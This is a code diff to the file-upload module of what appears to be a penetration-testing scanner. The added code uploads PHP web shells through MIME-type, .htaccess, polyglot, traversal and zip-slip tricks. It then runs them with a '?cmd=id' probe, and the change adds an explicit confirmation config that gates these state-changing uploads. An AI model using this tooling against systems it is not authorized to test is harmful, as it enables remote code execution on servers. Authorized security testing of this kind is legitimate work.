@@ -193,31 +193,62 @@ def try_upload(url: str, session: requests.Session,
         return None
 
 
-def check_execution(session: requests.Session, url: str,
-                    shell_path: str, probe_id: str) -> bool:
-    """Check if uploaded web shell is executed."""
-    urls_to_check = [
+def check_execution(session: requests.Session, url: str, shell_path: str,
+                    probe_id: str, retrieval_base: str = None):
+    """Return (mode, url): executed / source / None.
+
+    A response containing the marker *and* ``<?php`` is source disclosure, not
+    execution. Only a marker without PHP tags (or ``id`` output) proves code
+    ran.
+    """
+    urls_to_check = []
+    if retrieval_base:
+        urls_to_check.append(urljoin(retrieval_base, shell_path.lstrip("/")))
+    urls_to_check += [
         urljoin(url, shell_path),
         urljoin(url.rsplit("/", 1)[0] + "/uploads/", shell_path.lstrip("/")),
         urljoin(url, f"/uploads/{shell_path}"),
         urljoin(url, f"/files/{shell_path}"),
         urljoin(url, f"/media/{shell_path}"),
     ]
-    for check_url in urls_to_check:
+    for check_url in dict.fromkeys(urls_to_check):
         try:
             r = session.get(check_url, verify=False, timeout=8)
-            if probe_id in r.text or "PWNED" in r.text:
-                return True, check_url
-            # Try cmd parameter
+            text = r.text or ""
+            if probe_id in text:
+                if "<?php" in text or "<?=" in text:
+                    return "source", check_url
+                return "executed", check_url
             r2 = session.get(f"{check_url}?cmd=id", verify=False, timeout=8)
-            if re.search(r"uid=\d+", r2.text):
-                return True, check_url
+            if re.search(r"uid=\d+", r2.text or ""):
+                return "executed", check_url
         except Exception:
             pass
-    return False, None
+    return None, None
 
 
-def test_mime_bypass(url: str, session: requests.Session):
+def _uploaded_path(resp):
+    try:
+        data = resp.json()
+    except Exception:  # noqa: BLE001
+        data = None
+    if isinstance(data, dict):
+        for key in ("url", "path", "location", "file", "filename"):
+            value = data.get(key)
+            if isinstance(value, str) and value.startswith("/"):
+                return value
+            inner = data.get("data")
+            if isinstance(inner, dict):
+                value = inner.get(key)
+                if isinstance(value, str) and value.startswith("/"):
+                    return value
+    m = re.search(r'["\'](/?[^"\']+\.(?:php\d?|phtml|phar))["\']',
+                  resp.text or "", re.I)
+    return m.group(1) if m else None
+
+
+def test_mime_bypass(url: str, session: requests.Session, field: str = "file",
+                     retrieval_base: str = None, execute: bool = True):
     """Test MIME type / Content-Type bypass for PHP shell upload."""
     print(f"\033[1;35m[*] MIME bypass: {url}\033[0m")
 
@@ -250,24 +281,27 @@ def test_mime_bypass(url: str, session: requests.Session):
         if ".htaccess" in filename:
             content = b"AddType application/x-httpd-php .jpg\n"
 
-        r = try_upload(url, session, filename, content, ct)
+        r = try_upload(url, session, filename, content, ct, field=field)
         if r is None:
             continue
 
         status = r.status_code
         body = r.text
 
-        # Check for uploaded file path in response
-        path_match = re.search(
-            r'["\']?(/[^\s"\'<>]+(?:php|phtml|htaccess)[^\s"\'<>]*)["\']?',
-            body, re.IGNORECASE)
-
-        if status in [200, 201] and path_match:
-            shell_path = path_match.group(1)
-            executed, exec_url = check_execution(session, url, shell_path, probe_id)
-            if executed:
+        shell_path = _uploaded_path(r)
+        if status in [200, 201] and shell_path:
+            mode, exec_url = (None, None)
+            if execute:
+                mode, exec_url = check_execution(session, url, shell_path,
+                                                 probe_id, retrieval_base)
+            if mode == "executed":
                 finding("CRITICAL", f"Web shell uploaded and executed: {desc}",
-                        url, f"filename={filename}, ct={ct}", f"Executed at: {exec_url}")
+                        url, f"filename={filename}, ct={ct}",
+                        f"Executed at: {exec_url}")
+            elif mode == "source":
+                finding("HIGH", f"Uploaded PHP source readable (no execution): {desc}",
+                        url, f"filename={filename}, ct={ct}",
+                        f"Source at: {exec_url}")
             else:
                 finding("HIGH", f"File upload accepted (potential bypass): {desc}",
                         url, f"filename={filename}, ct={ct}", f"Path: {shell_path}")
@@ -294,10 +328,13 @@ def test_polyglot_upload(url: str, session: requests.Session):
             path_match = re.search(r'["\']?(/[^\s"\'<>]+)["\']?', r.text)
             if path_match:
                 shell_path = path_match.group(1)
-                executed, exec_url = check_execution(session, url, shell_path, probe_id)
-                if executed:
+                mode, exec_url = check_execution(session, url, shell_path, probe_id)
+                if mode == "executed":
                     finding("CRITICAL", f"Polyglot web shell executed: {desc}",
                             url, f"filename={filename}", f"Executed at: {exec_url}")
+                elif mode == "source":
+                    finding("HIGH", f"Polyglot PHP source readable: {desc}",
+                            url, f"filename={filename}", f"Source at: {exec_url}")
                 else:
                     finding("HIGH", f"Polyglot file uploaded: {desc}",
                             url, filename, r.text[:200])
@@ -439,11 +476,40 @@ def test_svg_xxe_upload(url: str, session: requests.Session, oob_domain: str = N
 # Main runner
 # ─────────────────────────────────────────────────────────
 
-def run(targets: List[str], auth_token: str = None, oob_domain: str = None):
+def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
+        upload: str = None):
+    """State-changing module: requires an explicit --upload config.
+
+    {
+      "confirm": true,
+      "allow_state_change": true,
+      "endpoints": [
+        {"url": "/api/upload", "field": "file", "retrieval": "/uploads/",
+         "execute": true}
+      ]
+    }
+    """
+    if not upload:
+        print("[SKIP] fileupload: no --upload config (uploads are state-changing)",
+              flush=True)
+        return []
+    try:
+        import json
+        with open(upload) as fh:
+            cfg = json.load(fh)
+    except Exception as e:  # noqa: BLE001
+        print(f"[ERROR] fileupload: cannot read config: {e}", flush=True)
+        return []
+    if cfg.get("confirm") is not True or cfg.get("allow_state_change") is not True:
+        print("[REFUSE] fileupload: confirm and allow_state_change must be true",
+              flush=True)
+        return []
+
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
     if auth_token:
         session.headers["Authorization"] = f"Bearer {auth_token}"
+    session.headers.update(cfg.get("headers") or {})
 
     for base_url in targets:
         ok, reason = probe_reachable(session, base_url)
@@ -452,14 +518,22 @@ def run(targets: List[str], auth_token: str = None, oob_domain: str = None):
             continue
 
         print(f"\n\033[1;35m[*] File Upload → {base_url}\033[0m")
+        specs = cfg.get("endpoints") or []
+        if not specs:
+            print("[SKIP] fileupload: config has no endpoints", flush=True)
+            continue
 
-        upload_urls = probe_upload_endpoints(base_url, session)
-        if not upload_urls:
-            # Try base URL itself
-            upload_urls = [urljoin(base_url, "/upload")]
-
-        for url in upload_urls[:5]:
-            test_mime_bypass(url, session)
+        for spec in specs[:10]:
+            path = spec.get("url") or spec.get("path") or "/upload"
+            url = path if path.startswith(("http://", "https://")) else urljoin(base_url, path)
+            field = spec.get("field", "file")
+            retrieval = spec.get("retrieval")
+            if retrieval:
+                retrieval = (retrieval if retrieval.startswith(("http://", "https://"))
+                             else urljoin(base_url, retrieval))
+            execute = spec.get("execute", True)
+            test_mime_bypass(url, session, field=field, retrieval_base=retrieval,
+                             execute=execute)
             test_polyglot_upload(url, session)
             test_path_traversal_upload(url, session)
             test_zip_slip(url, session)
